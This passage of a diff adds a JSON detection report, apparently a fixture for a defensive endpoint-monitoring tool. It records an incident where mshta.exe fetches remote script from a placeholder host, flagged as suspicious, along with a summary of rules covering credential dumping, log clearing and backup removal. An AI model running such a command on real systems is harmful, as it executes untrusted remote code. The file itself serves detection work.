+     }
+    ],
+    "incident_id": "INC:{DE300000-0000-0000-0000-000000000030}",
+    "mitre_techniques": [
+     "T1218.005"
+    ],
+    "reason_codes": [
+     "suspicious_lolbin"
+    ],
+    "recommended_actions": [
+     "inspect_command_line",
+     "review_incident",
+     "review_process_tree"
+    ],
+    "requires_human_review": true,
+    "risk_score": 82,
+    "severity": "high",
+    "updated_at": "2026-12-01T14:05:40Z",
+    "verdict": "suspicious"
+   },
+   "detail": {
+    "created_at": "2026-12-01T14:05:40Z",
+    "detection_count": 1,
+    "detections": [
+     {
+      "created_at": "2026-12-01T14:05:40Z",
+      "description": "MSHTA was invoked with a remote resource or script protocol rather than a local HTA file.",
+      "detection_id": "DET-LOL-002:{DE300000-0000-0000-0000-000000000030}",
+      "event_id": "{DE300000-0000-0000-0000-000000000030}",
+      "event_timestamp": "2026-12-01T14:05:00Z",
+      "evidence": {
+       "command_line": "mshta.exe https://files.example.invalid/help.hta",
+       "parent_process": "explorer.exe",
+       "process": "mshta.exe"
+      },
+      "host": "PC-03",
+      "mitre_techniques": [
+       "T1218.005"
+      ],
+      "process": "mshta.exe",
+      "risk_score": 82,
+      "rule_id": "DET-LOL-002",
+      "severity": "high",
+      "title": "MSHTA launched remote or inline script content"
+     }
+    ],
+    "event_count": 1,
+    "events": [
+     {
+      "category": "process_creation",
+      "command_line": "mshta.exe https://files.example.invalid/help.hta",
+      "destination_hostname": null,
+      "destination_ip": null,
+      "destination_port": null,
+      "event_id": "{DE300000-0000-0000-0000-000000000030}",
+      "host": "PC-03",
+      "initiated": null,
+      "original_file_name": "MSHTA.EXE",
+      "parent_process": "explorer.exe",
+      "parent_process_guid": "{DE300000-0000-0000-0000-000000000930}",
+      "process": "mshta.exe",
+      "process_guid": "{DE300000-0000-0000-0000-000000000030}",
+      "process_id": 4030,
+      "protocol": null,
+      "record_id": 17,
+      "source_hostname": null,
+      "source_ip": null,
+      "source_port": null,
+      "source_type": "sysmon",
+      "timestamp": "2026-12-01T14:05:00Z",
+      "user": "DEMO\\demo"
+     }
+    ],
+    "host": "PC-03",
+    "incident_id": "INC:{DE300000-0000-0000-0000-000000000030}",
+    "primary_event_id": "{DE300000-0000-0000-0000-000000000030}",
+    "process_guid": "{DE300000-0000-0000-0000-000000000030}",
+    "process_tree": [
+     {
+      "command_line": null,
+      "connections": [],
+      "depth": 0,
+      "detections": [],
+      "event_id": null,
+      "in_incident": false,
+      "process": "explorer.exe",
+      "process_guid": "{DE300000-0000-0000-0000-000000000930}",
+      "timestamp": null
+     },
+     {
+      "command_line": "mshta.exe https://files.example.invalid/help.hta",
+      "connections": [],
+      "depth": 1,
+      "detections": [
+       {
+        "created_at": "2026-12-01T14:05:40Z",
+        "description": "MSHTA was invoked with a remote resource or script protocol rather than a local HTA file.",
+        "detection_id": "DET-LOL-002:{DE300000-0000-0000-0000-000000000030}",
+        "event_id": "{DE300000-0000-0000-0000-000000000030}",
+        "event_timestamp": "2026-12-01T14:05:00Z",
+        "evidence": {
+         "command_line": "mshta.exe https://files.example.invalid/help.hta",
+         "parent_process": "explorer.exe",
+         "process": "mshta.exe"
+        },
+        "host": "PC-03",
+        "mitre_techniques": [
+         "T1218.005"
+        ],
+        "process": "mshta.exe",
+        "risk_score": 82,
+        "rule_id": "DET-LOL-002",
+        "severity": "high",
+        "title": "MSHTA launched remote or inline script content"
+       }
+      ],
+      "event_id": "{DE300000-0000-0000-0000-000000000030}",
+      "in_incident": true,
+      "process": "mshta.exe",
+      "process_guid": "{DE300000-0000-0000-0000-000000000030}",
+      "timestamp": "2026-12-01T14:05:00Z"
+     }
+    ],
+    "risk_score": 82,
+    "severity": "high",
+    "status": "open",
+    "title": "MSHTA launched remote or inline script content",
+    "updated_at": "2026-12-01T14:05:40Z",
+    "verdict": "suspicious"
+   }
+  }
+ ],
+ "summary": {
+  "detections": 11,
+  "detections_by_severity": {
+   "critical": 1,
+   "high": 6,
+   "low": 0,
+   "medium": 4
+  },
+  "events": 18,
+  "hosts": 3,
+  "last_event_at": "2026-12-01T14:05:40Z",
+  "open_incidents": 2,
+  "top_rules": [
+   {
+    "count": 1,
+    "rule_id": "DET-CRED-002",
+    "severity": "critical",
+    "title": "Process memory dump through comsvcs.dll"
+   },
+   {
+    "count": 1,
+    "rule_id": "DET-DEFENSE-002",
+    "severity": "high",
+    "title": "Windows event log cleared"
+   },
+   {
+    "count": 1,
+    "rule_id": "DET-DEFENSE-003",
+    "severity": "medium",
+    "title": "Windows tool running under another name"
+   },
+   {
+    "count": 1,
+    "rule_id": "DET-IMPACT-001",
+    "severity": "high",
+    "title": "Backups or recovery options removed"
+   },
+   {
+    "count": 1,
+    "rule_id": "DET-LOL-002",
+    "severity": "high",
+    "title": "MSHTA launched remote or inline script content"
+   },
+   {
+    "count": 1,
+    "rule_id": "DET-OFFICE-001",
+    "severity": "high",
+    "title": "Office application spawned a command interpreter"
+   }
+  ]
+ }
+}
